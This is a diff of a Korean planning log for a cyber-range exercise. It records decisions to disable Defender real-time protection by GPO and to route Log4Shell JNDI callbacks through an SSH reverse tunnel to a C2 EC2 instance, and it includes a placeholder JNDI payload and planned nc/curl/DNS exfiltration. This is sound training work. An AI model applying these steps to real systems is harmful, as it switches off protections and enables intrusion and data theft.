@@ -56,6 +56,7 @@ flowchart LR
 | D-31 | AI 노드 설계 | `SKY-AI01` = 노트북 C(ASUS TUF A14 `FA401UU-RG032`)에 Ubuntu 24.04 직접 설치(VM 아님), USB 유선랜 `10.20.40.20`. 입력은 Wazuh `alerts.json` 단일(SSH/SCP 22, 인덱서 9200 미사용), S3 증거 로그는 AI 입력 제외. Ollama 모델 `skylogis-qwen3:8b`·`skylogis-exaone:7.8b`·`skylogis-fsec:8b`(Foundation-Sec 1.1), `num_gpu 99`. D-15의 노트북 C 호스트 주소 `10.20.40.203`은 폐기 | 인덱서 `ai_reader` 9200 조회, 노트북 C VM + 호스트 `.203`, 모델 미정(O-09) | 원본 05 세부계획서 V1.2·06 가이드·07 실측 기록(사용자 제공 2026-12-05) |
 | D-32 | 1단계 JNDI 콜백 수신 경로 (C2 EC2) | 전용 C2 EC2(`skylogis-c2-ec2`, `t3.micro`, Ubuntu 24.04, 8 GB) `skylogis-pub-2a` 서브넷, EIP 할당. Kali → C2 EC2 SSH 리버스 터널(`ssh -R 1389:localhost:1389 -R 8888:localhost:8888 -R 4444:localhost:4444 ubuntu@<C2_EIP>`), 웹 EC2 → C2 EC2는 VPC 로컬 경로(`10.30.0.0/16 → local`). SG `skylogis-c2-sg`: 인바운드 SSH 22 ← Kali IP `/32`, 1389·8888·4444 ← `skylogis-web-sg`. `sshd_config`에 `GatewayPorts yes`. IAM 역할 없음. JNDI 페이로드 `${jndi:ldap://<C2_PRIVATE_IP>:1389/...}`. 실습 종료 후 즉시 terminate | 교육장 공유기 포트포워딩(NAT 뒤 Kali 직접 수신 불가), 핫스팟 공인 IP(불안정), GW EC2 경유(VPN 전용 역할 훼손), Kali를 WireGuard 피어로 추가(관제망·공격망 경계 훼손) | 사용자 확정(2026-12-05). APT 공격자가 자체 C2 인프라를 운영하는 현실적 시나리오에 가장 부합 |
 | D-33 | 피싱 수신 직원 | `EMP-014` 강현우(`kang.hw@skylogis.co`, 경영지원팀 `GG_Finance`). `SKY-PC01` 일상 로그온 사용자. 결산 실무 담당으로 피싱 프리텍스트("결산 누락분 긴급 요청")에 자연스러운 수신자 | 경영지원팀 `EMP-013`~`EMP-017` 나머지 4명 | 사용자 확정(2026-12-05). 결산 실무 담당 직원이 가장 자연스러운 표적 |
+| D-34 | Defender 상태 (`SKY-PC01`·`SKY-DC01`) | GPO로 **실시간 보호 끔**(`DisableRealtimeMonitoring = 1`). "보안 솔루션 미도입 중소기업" 설정 미흡 재현. 5단계 재발방지에서 실시간 보호 복원 + 정책 감사 항목으로 전환 | 실습 폴더 예외(예외 경로 사전 지정 필요, 예상 못한 차단 위험), Defender 유지(Mimikatz·SharpHound 등 3단계 도구 차단으로 킬체인 단절) | 사용자 확정(2026-12-05). 탐지 주체는 Wazuh+Suricata이며 Defender가 아님. 엔드포인트 보안 미도입이 진단 항목(ISMS-P 2.10.9) |
 
 ## 2. 미정 사항 (O-xx) — 담당자 확정 필요
 
@@ -80,7 +81,7 @@ stateDiagram-v2
 | O-05 | 모기업 제출 결산 파일 위치·제출 경로 | R-ATK | ① `\\SKY-DC01\Finance` 공유 폴더 ② `SKY-PC01` 로컬 ③ 메일 첨부 발송 모사 | `stage4`, `integrity-wateringhole` | 미정 |
 | O-06 | 1단계 JNDI 콜백(LDAP 1389·HTTP·리버스셸) 수신 경로 — Kali가 교육장 NAT 뒤에 있음 | R-ATK + R-AWS | — | `stage1`, `cloud-aws-web-dmz` | 종결 → D-32 |
 | O-07 | 5단계 유출 채널 (`nc` / `curl` / DNS 터널링) 출발 호스트·도착지 | R-ATK | O-02 결정에 종속 | `stage5`, `suricata-wazuh-rules` | 미정 |
-| O-08 | `SKY-PC01`·`SKY-DC01` Microsoft Defender 상태 | R-WIN | 실시간 보호 끔(설정 미흡 재현) / 실습 폴더 예외 / 유지 후 우회 없음(재현 불가 위험) | `onprem-workstation-sky-pc01`, `stage2~3` | 미정 |
+| O-08 | `SKY-PC01`·`SKY-DC01` Microsoft Defender 상태 | R-WIN | — | `onprem-workstation-sky-pc01`, `stage2~3` | 종결 → D-34 |
 | O-09 | 노트북 C 사양 및 로컬 LLM 모델 | R-AI | 사양 확인 후 7B~14B 양자화 모델 선정 | `04-ai` | 종결 → D-31 |
 | O-10 | 팀원 3명 이름·역할 배정 | 팀 | `wbs-schedule.md` §1 담당자 열 | `wbs-schedule` | 종결 → D-30 |
 | O-11 | AI 수집 계정 분리 — 현재 Wazuh VM 관리자 계정 `skysiem`(sudo 가능, 비밀번호 인증)을 `SKY-AI01`의 `alerts.json` 수집에 겸용 | R-SIEM (확정 R-PM) | ① 전용 읽기 계정 신설(`wazuh` 그룹만, sudo 없음) + SSH 키 인증 ② `skysiem` 유지 + SSH 키 인증으로만 전환 ③ 현 상태 유지(실습 기간 한정 위험 수용, 보고서에 잔여 위험 기록) | `accounts-registry` §4, `onprem-wazuh-siem` §6 | 미정 |
@@ -112,3 +113,4 @@ stateDiagram-v2
 | 2026-12-05 | D-30 팀 역할 재설계(O-10 종결), D-31 AI 노드 설계 반영(O-09 종결, 원본 05·06·07 문서 반영) | R-DOC |
 | 2026-12-05 | D-32 C2 EC2 콜백 경로 확정(O-06 종결): 전용 `skylogis-c2-ec2` + SSH 리버스 터널 | R-DOC |
 | 2026-12-05 | D-33 피싱 수신 직원 확정(O-03 종결): `EMP-014` 강현우 | R-DOC |
+| 2026-12-05 | D-34 Defender 실시간 보호 끔 확정(O-08 종결): GPO `DisableRealtimeMonitoring` | R-DOC |
